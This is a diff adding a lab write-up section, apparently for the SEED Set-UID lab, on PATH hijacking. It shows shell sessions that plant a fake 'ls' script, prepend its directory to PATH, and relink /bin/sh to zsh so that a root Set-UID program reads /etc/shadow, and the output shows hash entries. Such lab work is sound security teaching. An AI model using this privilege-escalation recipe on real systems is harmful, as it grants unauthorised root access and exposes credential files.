@@ -94,3 +94,34 @@ The only difference between the parent and child process environments when using
 ```
 
 Set-UID programs inherit most environment variables from the user's shell, including custom ones and `PATH`. However, `LD_LIBRARY_PATH` is typically ignored for security.
+
+## Task 6 - The PATH Environment Variable and Set-UID Programs
+
+```bash
+[10/14/25]seed@VM:~$ cat txt
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ gcc vulnls.c -o vulnls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo chown root vulnls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo chmod 4755 vulnls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ echo -e '#!/bin/sh\necho "Dangerous code!!!"' > /home/seed/ls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ chmod +x /home/seed/ls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ export PATH="/home/seed:$PATH"
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ls
+Dangerous code!!!
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./vulnls
+Dangerous code!!!
+```
+
+By placing a malicious `ls` script in `/home/seed` and modifying `PATH`, the Set-UID program executes the user's script instead of the real `/bin/ls`. However, due to security measures in Ubuntu (like privilege dropping in `/bin/dash`), the script runs with normal user privileges, not root.
+
+```bash
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ echo -e '#!/bin/sh\ncat /etc/shadow' > /home/seed/ls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./vulnls
+cat: /etc/shadow: Permission denied
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo ln -sf /bin/zsh /bin/sh
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./vulnls
+root:!:18590:0:99999:7:::
+daemon:*:18474:0:99999:7:::
+...
+```
+
+By changing the "malicious code" to run a root-only command, we are able to see in practice that the pogram does not have enought permissions to execute it. By chaning the shell to `zsh` (that doen't have the countermeasure mentioned earlier), we are able to check that the program now has permissions to run commands as root.
